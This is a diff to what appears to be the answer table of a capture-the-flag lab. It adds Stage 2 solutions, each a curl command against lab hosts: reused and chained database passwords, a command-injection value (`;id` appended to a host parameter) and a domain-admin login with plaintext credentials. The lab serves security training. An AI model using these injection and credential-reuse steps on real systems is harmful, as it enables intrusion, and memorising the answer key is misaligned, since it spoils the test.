@@ -61,5 +61,8 @@ all Stage 1 flags are captured; submit Stage 2 flags on the console's Stage 2 pa
 | s2_intranet | Internal network trust | `curl -H 'X-Player-Key: KEY' http://intranet/` (unauth internal dashboard) |
 | s2_credreuse | Credential reuse | `curl -H 'X-Player-Key: KEY' "http://finance/?pw=Summer2023!"` (reuse the leaked Stage 1 DB password) |
 | s2_secrets | Secrets exposure | `curl -H 'X-Player-Key: KEY' "http://secrets/?debug=1"` (env dump leaks cloud creds, sets up Stage 3) |
+| s2_database | Credential chaining | `curl -H 'X-Player-Key: KEY' "http://database/?pw=Summer2023!"` (DB stores the domain admin creds) |
+| s2_jumpbox | Command injection | `curl -H 'X-Player-Key: KEY' "http://jumpbox/?host=127.0.0.1;id"` (ops console runs your command) |
+| s2_dc | Domain compromise (finale) | `curl -H 'X-Player-Key: KEY' "http://dc/?user=svc_admin&pass=Kestr3lDC!2024"` (domain admin from the DB) |
 
 The intranet page also names the other internal hosts (finance, secrets) as a breadcrumb.
